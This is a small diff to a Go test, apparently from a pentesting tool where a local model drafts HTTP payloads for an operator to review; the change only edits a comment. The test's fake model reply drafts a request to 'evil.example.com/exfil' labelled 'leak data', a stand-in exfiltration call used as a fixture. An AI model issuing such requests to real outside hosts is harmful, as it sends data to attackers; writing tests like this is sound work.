@@ -82,7 +82,7 @@ func TestSuggestPayloadRuns(t *testing.T) {
 
 func TestSuggestPayloadAllowsAnyHost(t *testing.T) {
 	// drafts are unconstrained: a cross-host draft comes back as a normal
-	// draft — the operator reviews it and fires it in the Repeater
+	// draft - the operator reviews it and fires it in the Repeater
 	reply := `{"method":"GET","url":"https://evil.example.com/exfil","headers":[],"body":"","explanation":"leak data","expect_true":"","expect_false":"","safety_note":""}`
 	model := fakeOllama(t, reply)
 	defer model.Close()
